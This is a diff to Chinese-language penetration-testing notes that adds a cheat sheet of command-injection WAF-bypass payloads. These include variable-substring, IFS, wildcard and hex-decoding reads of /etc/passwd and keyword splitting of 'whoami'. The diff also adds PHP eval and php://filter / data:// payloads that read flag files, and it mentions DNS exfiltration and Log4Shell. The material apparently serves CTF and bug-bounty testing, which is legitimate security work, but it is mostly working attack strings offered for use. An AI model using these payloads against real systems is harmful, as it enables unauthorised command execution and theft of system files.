@@ -97,6 +97,57 @@ test;id         # 拼接在正常值后
 | 出网拦截 | DNS 外带（53 端口几乎不拦） |
 | WAF 关键字 | `WhOaMi` 大小写 / `whoami` / `wh\x6fami` / `a=w;b=hoami;$a$b` |
 
+**无字母数字 / 强过滤环境的构造法** `[本地 src-vuln-hunter rce-payloads]`（shell 层面生效，PHP `system`/`passthru` 直接可用；`eval` 场景见下一条）
+
+**取 `/` 的写法（2026-10 在 bash 5.x 本机实测，标注了失败条件）**：
+
+```bash
+# 稳的三种（HOME / PWD / OLDPWD 必以 / 开头）
+${HOME:0:1}      cat ${HOME:0:1}etc${HOME:0:1}passwd
+${PWD:${#}:1}    # 无位置参数时 $#=0，取 PWD 首字符
+${PATH:0:1}
+
+# 不稳：只在 PATH 以 /usr 开头时才得到 "/"（典型 Debian/Kali 成立，自建环境常见失败，实测得到 "/home/..."）
+${PATH%%u*}
+${PWD::${#SHLVL}}   # 依赖 SHLVL 位数，实测当前环境得到 "/"，不保证通用
+```
+
+> ⚠️ **前提：仅 bash/ash 系**。`dash`（Debian 的 `/bin/sh` 默认实现）不支持子串展开，同一串会报 `Bad substitution`——请求打到一个 `sh -c` 的注入点就整族失效，别把「语法不被支持」误判成「被 WAF 拦」。
+
+```bash
+# 关键手法已在本机 bash 验证（2026-10）：IFS 拆词 / 变量污染 / echo -e 与 xxd 十六进制还原；
+# 通配符与路径部分依赖目标文件布局，未逐一验证
+${HOME:0:1}bi?${HOME:0:1}ca?${IFS}${HOME:0:1}et?${HOME:0:1}??sswd   # 通配符绕关键字
+IFS=];b=cat]/etc/passwd;$b                      # 重定义 IFS 当空格（$b = "cat]"）
+w${u}h${u}o${u}a${u}m${u}i                      # 变量污染拆关键字（需先定义 $u）
+cat `echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64"`   # 十六进制还原
+cat `xxd -r -p <<< 2f6574632f706173737764`      # xxd 还原（有 xxd 时最省事）
+tac / nl / more / less / head / sort / rev      # cat 的替代品
+fla?.php / fl*.* / /???/???/????64              # 通配符猜路径（如 /bin/base64 的四段式）
+```
+
+> 三个**已剔除**的写法（材料原文有、实测不成立）：`/=${PWD::${#SHLVL}}`（右值确实得到 `/`，但拼成 `/=/` 不是可执行命令）、`a=${USER:~A}`（`~A` 不是合法子串语法，结果为空）、`${PATH:0:1}...` 在非 bash 下整串失效（改为 `${HOME:0:1}` 版本）。
+
+**PHP eval / 伪协议场景的读文件替补**（`system` 被禁时）`[本地 src-vuln-hunter rce-payloads]`：
+
+```text
+show_source('flag.php');  highlight_file('flag.php');  file_get_contents('flag.php');
+readfile('flag.php');  include('flag.php');echo $flag;
+var_dump(get_defined_vars());  print_r(scandir('.'));
+glob:///*                                         # 列根目录（open_basedir 生效时可能被拦；`+DirectoryIterator` 之类拼接写法来源不明，未验证）
+PDO->query("select load_file('/flag')")
+```
+
+**代码执行入口的伪协议载荷**：
+
+```text
+?c=include%0a$_GET[1]?>&1=php://filter/convert.base64-encode/resource=flag.php
+?c=data://text/plain,<?=system("tac fla?.???");?>
+?c=./???/????????[@-[]              # 单文件挑战专用（通配匹配可执行文件+字符类），通用性未验证，先本地复现再上
+```
+
+> 出处说明：上述构造均为公开技巧（PayloadsAllTheThings Command Injection / PHP 章节同源），本仓库未逐条实测；**用前先在本地同版本环境验一遍**，避免把语法错误当成「被拦」。
+
 ### 4.3 Log4Shell（CVE-2021-44228）`[本地 src-hunter 00-index.md §3.3 / 10-framework.md]`
 
 影响 Log4j 2.0–2.14.1，修复 2.17.0+（2.15/2.16 仍有绕过），CVSS 10.0。**每个会被记日志的字段都试**：
